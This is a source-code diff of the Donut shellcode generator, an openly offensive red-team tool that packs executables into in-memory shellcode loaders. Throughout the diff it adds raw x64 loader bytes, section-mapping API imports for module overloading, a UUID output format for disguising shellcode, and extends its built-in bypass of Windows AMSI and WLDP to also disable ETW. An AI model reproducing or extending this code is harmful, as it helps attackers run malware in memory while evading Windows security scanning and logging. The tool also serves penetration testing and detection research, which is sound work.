@@ -49,11 +49,15 @@ static API_IMPORT api_imports[] = {
   {KERNEL32_DLL, "GetModuleHandleA"},
   {KERNEL32_DLL, "VirtualAlloc"},
   {KERNEL32_DLL, "VirtualFree"},
+  {KERNEL32_DLL, "VirtualQuery"},
+  {KERNEL32_DLL, "VirtualProtect"},
   {KERNEL32_DLL, "Sleep"},
   {KERNEL32_DLL, "MultiByteToWideChar"},
   {KERNEL32_DLL, "GetUserDefaultLCID"},
+  {KERNEL32_DLL, "WaitForSingleObject"},
   {KERNEL32_DLL, "CreateThread"},
   {KERNEL32_DLL, "CreateFileA"},
+  {KERNEL32_DLL, "GetFileSizeEx"},
   {KERNEL32_DLL, "GetThreadContext"},
   {KERNEL32_DLL, "GetCurrentThread"},
   {KERNEL32_DLL, "GetCurrentProcess"},
@@ -64,6 +68,7 @@ static API_IMPORT api_imports[] = {
   {KERNEL32_DLL, "GetProcessHeap"},
   {KERNEL32_DLL, "HeapFree"},
   {KERNEL32_DLL, "GetLastError"},
+  {KERNEL32_DLL, "CloseHandle"},
         
   {SHELL32_DLL,  "CommandLineToArgvW"},
   
@@ -105,8 +110,13 @@ static API_IMPORT api_imports[] = {
   {NTDLL_DLL,    "RtlGetCompressionWorkSpaceSize"},
   {NTDLL_DLL,    "RtlDecompressBuffer"},
   {NTDLL_DLL,    "NtContinue"},
-  {KERNEL32_DLL, "AddVectoredExceptionHandler"},
-  {KERNEL32_DLL, "RemoveVectoredExceptionHandler"},
+  {NTDLL_DLL,    "NtCreateSection"},
+  {NTDLL_DLL,    "NtMapViewOfSection"},
+  {NTDLL_DLL,    "NtUnmapViewOfSection"},
+  //{KERNEL32_DLL, "AddVectoredExceptionHandler"},
+  //{KERNEL32_DLL, "RemoveVectoredExceptionHandler"},
+  //{NTDLL_DLL,    "RtlFreeUnicodeString"},
+  //{NTDLL_DLL,    "RtlFreeString"},
   
   { NULL, NULL }   // last one always contains two NULL pointers
 };
@@ -988,18 +998,12 @@ static int build_instance(PDONUT_CONFIG c) {
       if(c->thread != 0) {
         DPRINT("Copying strings required to intercept exit-related API");
         // these exit-related API will be replaced with pointer to RtlExitUserThread
-        strcpy(inst->exit_api, "ExitProcess;exit;_exit;_cexit;_c_exit;quick_exit;_Exit");
+        strcpy(inst->exit_api, "ExitProcess;exit;_exit;_cexit;_c_exit;quick_exit;_Exit;_o_exit");
       }
     }
 
     // decoy module path
-    if (c->decoy[0] != 0)
-    {
-      wcscpy((wchar_t*)inst->decoy, L"\\??\\");
-      wchar_t wcFileName[MAX_PATH];
-      mbstowcs(wcFileName, c->decoy, MAX_PATH);
-      wcsncat((wchar_t*)inst->decoy, wcFileName, MAX_PATH);
-    }
+    strcpy(inst->decoy, c->decoy);
     
     // if the module will be downloaded
     // set the URL parameter and request verb
@@ -1155,6 +1159,9 @@ static int save_loader(PDONUT_CONFIG c) {
         case DONUT_FORMAT_HEX:
           strncpy(c->output, "loader.hex", DONUT_MAX_NAME-1);
           break;
+        case DONUT_FORMAT_UUID:
+          strncpy(c->output, "loader.uuid", DONUT_MAX_NAME-1);
+          break;
       }
     }
     // save loader to file
@@ -1197,6 +1204,10 @@ static int save_loader(PDONUT_CONFIG c) {
         DPRINT("Saving loader as Hex string");
         err = hex_template(c->pic, c->pic_len, fd);
         break;
+      case DONUT_FORMAT_UUID:
+        DPRINT("Saving loader as UUID string");
+        err = uuid_template(c->pic, c->pic_len, fd);
+        break;
     }
     fclose(fd);
     DPRINT("Leaving with error :  %" PRId32, err);
@@ -1213,6 +1224,25 @@ static int save_loader(PDONUT_CONFIG c) {
  *   OUTPUT : Donut error code.
  */
 static int build_loader(PDONUT_CONFIG c) {
+    static unsigned char LOADER_EXE_X64_RSP_ALIGN[] = {
+        // push rbp
+        0x55,
+        // mov rbp, rsp
+        0x48, 0x89, 0xE5,
+        // and rsp, -0x10
+        0x48, 0x83, 0xE4, 0xF0,
+        // sub rsp, 0x20
+        0x48, 0x83, 0xEC, 0x20,
+        // call $ + 5
+        0xE8, 0x05, 0x00, 0x00, 0x00,
+        // mov rsp, rbp
+        0x48, 0x89, 0xEC,
+        // pop rbp
+        0x5D,
+        // ret
+        0xC3
+    };
+
     uint8_t *pl;
     uint32_t t;
     
@@ -1222,16 +1252,18 @@ static int build_loader(PDONUT_CONFIG c) {
     } else 
     // target is amd64?
     if(c->arch == DONUT_ARCH_X64) {
-      c->pic_len = sizeof(LOADER_EXE_X64) + c->inst_len + 32;
+      c->pic_len = sizeof(LOADER_EXE_X64_RSP_ALIGN) +
+                   sizeof(LOADER_EXE_X64) + c->inst_len + 32;
     } else 
     // target can be both x86 and amd64?
     if(c->arch == DONUT_ARCH_X84) {
       c->pic_len = sizeof(LOADER_EXE_X86) + 
+                   sizeof(LOADER_EXE_X64_RSP_ALIGN) + 
                    sizeof(LOADER_EXE_X64) + c->inst_len + 32;
     }
     // allocate memory for shellcode
     c->pic = malloc(c->pic_len);
-     
+    
     if(c->pic == NULL) {
       DPRINT("Unable to allocate %" PRId32 " bytes of memory for loader.", c->pic_len);
       return DONUT_ERROR_NO_MEMORY;
@@ -1271,15 +1303,7 @@ static int build_loader(PDONUT_CONFIG c) {
 
       // ensure stack is 16-byte aligned for x64 for Microsoft x64 calling convention
       
-      // and rsp, -0x10
-      PUT_BYTE(pl, 0x48);
-      PUT_BYTE(pl, 0x83);
-      PUT_BYTE(pl, 0xE4);
-      PUT_BYTE(pl, 0xF0);
-      // push rcx
-      // this is just for alignment, any 8 bytes would do
-      PUT_BYTE(pl, 0x51);
-
+      PUT_BYTES(pl, LOADER_EXE_X64_RSP_ALIGN, sizeof(LOADER_EXE_X64_RSP_ALIGN));
       PUT_BYTES(pl, LOADER_EXE_X64, sizeof(LOADER_EXE_X64));
     } else 
     // x86 + AMD64?
@@ -1296,19 +1320,12 @@ static int build_loader(PDONUT_CONFIG c) {
       // js dword x86_code
       PUT_BYTE(pl, 0x0F);
       PUT_BYTE(pl, 0x88);
-      PUT_WORD(pl,  sizeof(LOADER_EXE_X64) + 5);
+      PUT_WORD(pl,  sizeof(LOADER_EXE_X64_RSP_ALIGN) + sizeof(LOADER_EXE_X64));
       
       // ensure stack is 16-byte aligned for x64 for Microsoft x64 calling convention
       
-      // and rsp, -0x10
-      PUT_BYTE(pl, 0x48);
-      PUT_BYTE(pl, 0x83);
-      PUT_BYTE(pl, 0xE4);
-      PUT_BYTE(pl, 0xF0);
-      // push rcx
-      // this is just for alignment, any 8 bytes would do
-      PUT_BYTE(pl, 0x51);
 
+      PUT_BYTES(pl, LOADER_EXE_X64_RSP_ALIGN, sizeof(LOADER_EXE_X64_RSP_ALIGN));
       PUT_BYTES(pl, LOADER_EXE_X64, sizeof(LOADER_EXE_X64));
       // pop edx
       PUT_BYTE(pl, 0x5A);
@@ -1347,7 +1364,7 @@ static int validate_loader_cfg(PDONUT_CONFIG c) {
       return DONUT_ERROR_INVALID_PARAMETER;
     }
     
-    if(c->format < DONUT_FORMAT_BINARY || c->format > DONUT_FORMAT_HEX) {
+    if(c->format < DONUT_FORMAT_BINARY || c->format > DONUT_FORMAT_UUID) {
       DPRINT("Format type %" PRId32 " is invalid.", c->format);
       return DONUT_ERROR_INVALID_FORMAT;
     }
@@ -1425,7 +1442,7 @@ static int validate_loader_cfg(PDONUT_CONFIG c) {
        c->bypass != DONUT_BYPASS_ABORT    &&
        c->bypass != DONUT_BYPASS_CONTINUE)
     {
-      DPRINT("Option to bypass AMSI/WDLP %"PRId32" is invalid.", c->bypass);
+      DPRINT("Option to bypass AMSI/WDLP/ETW %"PRId32" is invalid.", c->bypass);
       return DONUT_ERROR_BYPASS_INVALID;
     }
 
@@ -1978,11 +1995,15 @@ static int validate_exit(opt_arg *arg, void *args) {
       if(!strcasecmp("process", str)) {
         arg->u32 = DONUT_OPT_EXIT_PROCESS;
       }
+      if(!strcasecmp("block", str)) {
+        arg->u32 = DONUT_OPT_EXIT_BLOCK;
+      }
     }
     
     switch(arg->u32) {
       case DONUT_OPT_EXIT_THREAD:
       case DONUT_OPT_EXIT_PROCESS:
+      case DONUT_OPT_EXIT_BLOCK:
         break;
       default: {
         printf("WARNING: Invalid exit option specified: %"PRId32" -- setting to thread\n", arg->u32);
@@ -2130,8 +2151,8 @@ static void usage (void) {
     printf("       -a,--arch: <arch>,--cpu: <arch>         Target architecture : 1=x86, 2=amd64, 3=x86+amd64(default).\n");
     printf("       -o,--output: <path>                     Output file to save loader. Default is \"loader.bin\"\n");
     printf("       -f,--format: <format>                   Output format. 1=Binary (default), 2=Base64, 3=C, 4=Ruby, 5=Python, 6=Powershell, 7=C#, 8=Hex\n");
-    printf("       -y,--fork: <addr>                       Create thread for loader and continue execution at <addr> supplied.\n");
-    printf("       -x,--exit: <action>                     Exit behaviour. 1=Exit thread (default), 2=Exit process\n\n");
+    printf("       -y,--fork: <offset>                     Create a new thread for the loader and continue execution at <offset> relative to the host process's executable.\n");
+    printf("       -x,--exit: <action>                     Exit behaviour. 1=Exit thread (default), 2=Exit process, 3=Do not exit or cleanup and block indefinitely\n\n");
     
     printf("                   -FILE OPTIONS-\n\n");
     printf("       -c,--class: <namespace.class>           Optional class name. (required for .NET DLL)\n");
@@ -2149,7 +2170,7 @@ static void usage (void) {
 #else
     printf("       -z,--compress: <engine>                 Pack/Compress file. 1=None, 2=aPLib\n");
 #endif
-    printf("       -b,--bypass: <level>                    Bypass AMSI/WLDP : 1=None, 2=Abort on fail, 3=Continue on fail.(default)\n\n");
+    printf("       -b,--bypass: <level>                    Bypass AMSI/WLDP/ETW : 1=None, 2=Abort on fail, 3=Continue on fail.(default)\n\n");
     printf("       -k,--headers: <level>                   Preserve PE headers. 1=Overwrite (default), 2=Keep all\n\n");
     printf("       -j,--decoy: <level>                     Optional path of decoy module for Module Overloading.\n\n");
     
@@ -2169,7 +2190,7 @@ int main(int argc, char *argv[]) {
     char         *inst_type[2]= { "Embedded", "HTTP" };
     
     printf("\n");
-    printf("  [ Donut shellcode generator v0.9.3 (built " __DATE__ " " __TIME__ ")\n");
+    printf("  [ Donut shellcode generator v1 (built " __DATE__ " " __TIME__ ")\n");
     printf("  [ Copyright (c) 2019-2021 TheWover, Odzhan\n\n");
     
     // zero initialize configuration
@@ -2178,7 +2199,7 @@ int main(int argc, char *argv[]) {
     // default settings
     c.inst_type = DONUT_INSTANCE_EMBED;   // file is embedded
     c.arch      = DONUT_ARCH_X84;         // dual-mode (x86+amd64)
-    c.bypass    = DONUT_BYPASS_CONTINUE;  // continues loading even if disabling AMSI/WLDP fails
+    c.bypass    = DONUT_BYPASS_CONTINUE;  // continues loading even if disabling AMSI/WLDP/ETW fails
     c.headers   = DONUT_HEADERS_OVERWRITE;// overwrites PE headers
     c.format    = DONUT_FORMAT_BINARY;    // default output format
     c.compress  = DONUT_COMPRESS_NONE;    // compression is disabled by default
@@ -2206,7 +2227,7 @@ int main(int argc, char *argv[]) {
     get_opt(argc, argv, OPT_TYPE_FLAG,   &c.thread,  "t",   "thread",          NULL);
     get_opt(argc, argv, OPT_TYPE_FLAG,   &c.unicode, "w",   "unicode",         NULL);
     get_opt(argc, argv, OPT_TYPE_DEC,    &c.exit_opt,"x",   "exit",            validate_exit);
-    get_opt(argc, argv, OPT_TYPE_HEX64,  &c.oep,     "y",   "oep;fork",        NULL);
+    get_opt(argc, argv, OPT_TYPE_HEX,    &c.oep,     "y",   "oep;fork",        NULL);
     get_opt(argc, argv, OPT_TYPE_DEC,    &c.compress,"z",   "compress",        NULL);
     
     // no file? show usage and exit
@@ -2289,7 +2310,7 @@ int main(int argc, char *argv[]) {
       printf("  [ Upload to     : %s\n", c.server);
     }
     
-    printf("  [ AMSI/WDLP     : %s\n",
+    printf("  [ AMSI/WDLP/ETW : %s\n",
       c.bypass == DONUT_BYPASS_NONE  ? "none" : 
       c.bypass == DONUT_BYPASS_ABORT ? "abort" : "continue");
 
@@ -2299,7 +2320,7 @@ int main(int argc, char *argv[]) {
     
     printf("  [ Shellcode     : \"%s\"\n", c.output);
     if(c.oep != 0) {
-      printf("  [ OEP           : 0x%"PRIX64"\n", c.oep);
+      printf("  [ OEP           : 0x%"PRIX32"\n", c.oep);
     }
 
     // if decoy supplied, display the path
@@ -2309,7 +2330,8 @@ int main(int argc, char *argv[]) {
     
     printf("  [ Exit          : %s\n", 
       c.exit_opt == DONUT_OPT_EXIT_THREAD ? "Thread" : 
-      c.exit_opt == DONUT_OPT_EXIT_PROCESS ? "Process" : "Undefined");
+      c.exit_opt == DONUT_OPT_EXIT_PROCESS ? "Process" : 
+      c.exit_opt == DONUT_OPT_EXIT_BLOCK ? "Block" : "Undefined");
     DonutDelete(&c);
     return 0;
 }
